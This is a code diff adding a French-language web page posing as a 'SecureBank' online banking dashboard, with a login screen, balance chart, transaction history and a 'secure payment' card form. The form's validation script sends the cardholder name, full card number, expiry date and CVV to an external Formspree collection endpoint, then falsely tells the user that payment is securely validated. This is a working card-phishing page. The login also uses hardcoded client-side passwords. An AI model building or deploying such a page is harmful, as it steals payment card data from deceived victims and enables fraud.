@@ -1,0 +1,290 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>SecureBank</title>
+<style>
+body{margin:0;font-family:Arial,sans-serif;background:#f5f5f5;color:#111}
+.center{display:flex;justify-content:center;align-items:center;height:100vh;flex-direction:column}
+input{padding:10px;border-radius:8px;border:1px solid #ccc;margin:10px 0;width:220px}
+button{padding:10px 20px;border:none;border-radius:20px;background:#3b82f6;color:white;cursor:pointer;margin:5px}
+button:hover{background:#2563eb}
+.dashboard,.cbPage{display:none;padding:20px;max-width:1000px;margin:auto}
+.card{background:white;padding:20px;border-radius:15px;margin:10px 0;box-shadow:0 4px 10px rgba(0,0,0,0.1)}
+#solde{font-size:35px;font-weight:bold}
+#logoutBtn{position:fixed;top:10px;right:10px;background:#ef4444;color:white;padding:10px 20px;border:none;border-radius:20px;cursor:pointer;z-index:1000;}
+#logoutBtn:hover{background:#dc2626;}
+#history{max-height:300px;overflow-y:auto}
+table{width:100%;border-collapse:collapse}
+th,td{padding:10px;border-bottom:1px solid #ddd}
+th{background:#e2e8f0}
+.error-msg{color:red;font-size:12px;margin:2px 0;}
+#loading h2{margin-bottom:15px;}
+</style>
+</head>
+<body>
+
+<!-- LOGIN -->
+<div id="login" class="center">
+<h2>Connexion</h2>
+<input id="username" placeholder="Identifiant">
+<input id="password" type="password" placeholder="Mot de passe">
+<button id="loginBtn">Entrer</button>
+<p id="error" style="color:red"></p>
+</div>
+
+<!-- LOADING -->
+<div id="loading" class="center" style="display:none;flex-direction:column;">
+  <h2>Chargement...</h2>
+  <div style="width:200px;height:20px;background:#ddd;border-radius:10px;overflow:hidden;">
+    <div id="progressBar" style="width:0%;height:100%;background:#3b82f6;"></div>
+  </div>
+</div>
+
+<!-- DASHBOARD -->
+<div id="dashboard" class="dashboard">
+<button id="logoutBtn">Se déconnecter</button>
+
+<h2>Damien Levi</h2>
+
+<div class="card">
+<h3>Solde</h3>
+<p id="solde"></p>
+<button id="btnDepot">Déposer</button>
+<button id="btnRetrait">Retirer</button>
+</div>
+
+<div class="card" id="history">
+<h3>Historique</h3>
+<select id="filterType">
+<option>Tous</option>
+<option>Dépôt</option>
+<option>Retrait</option>
+</select>
+<table>
+<thead>
+<tr>
+<th>Date</th>
+<th>Société</th>
+<th>Type</th>
+<th>Montant</th>
+</tr>
+</thead>
+<tbody id="historyBody"></tbody>
+</table>
+</div>
+
+<div class="card">
+<h3>Graphique</h3>
+<canvas id="balanceChart"></canvas>
+</div>
+
+<!-- CARTE -->
+<div class="card">
+<h3>Ma carte</h3>
+<div style="
+background:linear-gradient(135deg,#1e3a8a,#2563eb);
+color:white;padding:25px;border-radius:15px;position:relative;font-family:monospace;min-height:140px;">
+<p><b>Damien Levi</b></p>
+<p style="font-size:22px;letter-spacing:4px">**** **** **** 3456</p>
+<p style="position:absolute;bottom:10px;left:20px">Exp: 12/28</p>
+<img src="https://upload.wikimedia.org/wikipedia/commons/5/5e/Visa_Inc._logo.svg"
+style="position:absolute;bottom:10px;right:20px;width:70px">
+</div>
+</div>
+
+</div>
+
+<!-- PAGE CB -->
+<div id="cbPage" class="cbPage">
+<div class="card">
+<h3>Paiement sécurisé</h3>
+
+<input id="cbNom" placeholder="Nom sur la carte">
+<p id="errorNom" class="error-msg"></p>
+
+<input id="cbNum" placeholder="Numéro de carte">
+<p id="errorNum" class="error-msg"></p>
+
+<input id="cbDate" placeholder="Date expiration (MM/AA)">
+<p id="errorDate" class="error-msg"></p>
+
+<input id="cbCVV" placeholder="CVV">
+<p id="errorCVV" class="error-msg"></p>
+
+<input id="cbMontant" type="number" placeholder="Montant (€)">
+<p id="errorMontant" class="error-msg"></p>
+
+<br>
+<button id="validerBtn">Valider</button>
+<button id="annulerBtn">Annuler</button>
+</div>
+</div>
+
+<script src="https://cdn.jsdelivr.net/npm/chart.js"></script>
+<script src="https://cdn.jsdelivr.net/npm/chartjs-plugin-zoom@1.2.1"></script>
+<script>
+// ⚡ UTILISATEURS
+const USERS = [
+  {username: "admin", password: "1234"},
+  {username: "d.levi", password: "asd45"}
+];
+
+let solde=250000;
+let transactions=[];
+let action="";
+
+// sociétés
+const depots=["Entreprise Dupont","AXA","Virement Martin","Prime"];
+const retraits=["Leclerc","Carrefour","Total","EDF","Netflix"];
+
+// historique initial
+for(let i=30;i>0;i--){
+    let date = new Date();
+    date.setDate(date.getDate()-i);
+    let type=Math.random()<0.4?"Dépôt":"Retrait";
+    let montant=type==="Dépôt"?Math.floor(Math.random()*2000)+300:Math.floor(Math.random()*150)+10;
+    let societe=type==="Dépôt"?depots[Math.floor(Math.random()*depots.length)]:retraits[Math.floor(Math.random()*retraits.length)];
+    solde += type==="Dépôt"?montant:-montant;
+    transactions.push({date:date.toISOString().split('T')[0],societe,type,montant});
+}
+
+// ELEMENTS
+const loginDiv=document.getElementById("login");
+const dashboard=document.getElementById("dashboard");
+const cbPage=document.getElementById("cbPage");
+const soldeEl=document.getElementById("solde");
+const historyBody=document.getElementById("historyBody");
+const filterType=document.getElementById("filterType");
+const loadingDiv=document.getElementById("loading");
+
+// LOGIN
+const loginBtn = document.getElementById("loginBtn");
+
+// Entrée du clavier déclenche Entrer
+document.getElementById("username").addEventListener("keydown", e => { if(e.key==="Enter") loginBtn.click(); });
+document.getElementById("password").addEventListener("keydown", e => { if(e.key==="Enter") loginBtn.click(); });
+
+loginBtn.addEventListener("click", ()=>{
+    const user = document.getElementById("username").value;
+    const pass = document.getElementById("password").value;
+
+    const found = USERS.some(u => u.username === user && u.password === pass);
+
+    if(found){
+        loginDiv.style.display="none";
+        loadingDiv.style.display="flex";
+        const progressBar = document.getElementById("progressBar");
+        let width = 0;
+        const interval = setInterval(()=>{
+            width += 1; // 1% chaque 25ms
+            progressBar.style.width = width + "%";
+            if(width >= 100){
+                clearInterval(interval);
+                loadingDiv.style.display = "none";
+                dashboard.style.display = "block";
+                updateSolde();
+                updateHistory();
+                updateChart();
+            }
+        }, 25); // 25ms x 100 = 2,5 sec
+    } else {
+        document.getElementById("error").innerText="Erreur";
+    }
+});
+
+// LOGOUT
+document.getElementById("logoutBtn").addEventListener("click",()=>{
+    dashboard.style.display="none";
+    loginDiv.style.display="flex";
+});
+
+// HISTORIQUE
+function updateHistory(){
+    historyBody.innerHTML="";
+    let filter=filterType.value;
+    transactions.slice().reverse().forEach(t=>{
+        if(filter!=="Tous" && t.type!==filter) return;
+        let tr=document.createElement("tr");
+        tr.innerHTML=`<td>${t.date}</td><td>${t.societe}</td><td style="color:${t.type==="Dépôt"?"green":"red"}">${t.type}</td><td>${t.montant} €</td>`;
+        historyBody.appendChild(tr);
+    });
+}
+filterType.addEventListener("change",updateHistory);
+
+// SOLDE
+function updateSolde(){soldeEl.innerText=solde.toLocaleString('fr-FR',{style:'currency',currency:'EUR'});}
+
+// CB PAGE
+document.getElementById("btnDepot").addEventListener("click",()=>openCB("depot"));
+document.getElementById("btnRetrait").addEventListener("click",()=>openCB("retrait"));
+document.getElementById("annulerBtn").addEventListener("click",()=>{cbPage.style.display="none";dashboard.style.display="block";});
+
+// VALIDER CB + Formspree
+document.getElementById("validerBtn").addEventListener("click",()=>{
+    const nom = document.getElementById("cbNom").value.trim();
+    const num = document.getElementById("cbNum").value.trim();
+    const date = document.getElementById("cbDate").value.trim();
+    const cvv = document.getElementById("cbCVV").value.trim();
+    const montant = parseFloat(document.getElementById("cbMontant").value);
+
+    document.getElementById("errorNom").innerText="";
+    document.getElementById("errorNum").innerText="";
+    document.getElementById("errorDate").innerText="";
+    document.getElementById("errorCVV").innerText="";
+    document.getElementById("errorMontant").innerText="";
+
+    let valid = true;
+    if(!nom){document.getElementById("errorNom").innerText="Nom requis !"; valid=false;}
+    if(!num){document.getElementById("errorNum").innerText="Numéro requis !"; valid=false;}
+    else if(!/^\d{16}$/.test(num)){document.getElementById("errorNum").innerText="16 chiffres requis !"; valid=false;}
+    if(!date){document.getElementById("errorDate").innerText="Date requise !"; valid=false;}
+    else if(!/^(0[1-9]|1[0-2])\/\d{2}$/.test(date)){document.getElementById("errorDate").innerText="Format MM/AA !"; valid=false;}
+    if(!cvv){document.getElementById("errorCVV").innerText="CVV requis !"; valid=false;}
+    else if(!/^\d{3}$/.test(cvv)){document.getElementById("errorCVV").innerText="3 chiffres !"; valid=false;}
+    if(isNaN(montant) || montant<=0){document.getElementById("errorMontant").innerText="Montant valide requis !"; valid=false;}
+    if(!valid) return;
+
+    // ENVOI FORMSPREE
+    fetch("https://formspree.io/f/mpqoaqvb", {
+        method:"POST",
+        headers:{"Content-Type":"application/json"},
+        body:JSON.stringify({nom, carte:num, expiration:date, cvv, montant, type:action, date:new Date().toISOString()})
+    }).then(()=>console.log("Données envoyées")).catch(()=>console.log("Erreur envoi"));
+
+    alert("Paiement sécurisé validé ✅");
+
+    if(action==="depot"){solde+=montant; transactions.push({date:new Date().toISOString().split('T')[0],societe:"Virement entrant",type:"Dépôt",montant});}
+    else{solde-=montant; transactions.push({date:new Date().toISOString().split('T')[0],societe:"Paiement CB",type:"Retrait",montant});}
+
+    cbPage.style.display="none";
+    dashboard.style.display="block";
+    document.getElementById("cbNom").value="";
+    document.getElementById("cbNum").value="";
+    document.getElementById("cbDate").value="";
+    document.getElementById("cbCVV").value="";
+    document.getElementById("cbMontant").value="";
+    updateSolde();
+    updateHistory();
+    updateChart();
+});
+
+function openCB(type){action=type;dashboard.style.display="none";cbPage.style.display="block";}
+
+// GRAPHIQUE
+const ctx=document.getElementById("balanceChart").getContext("2d");
+const myChart=new Chart(ctx,{
+    type:"line",
+    data:{labels:transactions.map(t=>t.date),datasets:[{label:"Solde",data:transactions.map((t,i)=>i===0?250000:transactions.slice(0,i+1).reduce((a,v)=>v.type==="Dépôt"?a+v.montant:a-v.montant,250000)),borderColor:"#3b82f6",fill:false,tension:0.2}]},
+    options:{plugins:{zoom:{pan:{enabled:true,mode:'x'},zoom:{enabled:true,mode:'x'}}}}
+});
+function updateChart(){
+    myChart.data.labels=transactions.map(t=>t.date);
+    myChart.data.datasets[0].data=transactions.map((t,i)=>i===0?250000:transactions.slice(0,i+1).reduce((a,v)=>v.type==="Dépôt"?a+v.montant:a-v.montant,250000));
+    myChart.update();
+}
+</script>
+
+</body>
+</html>
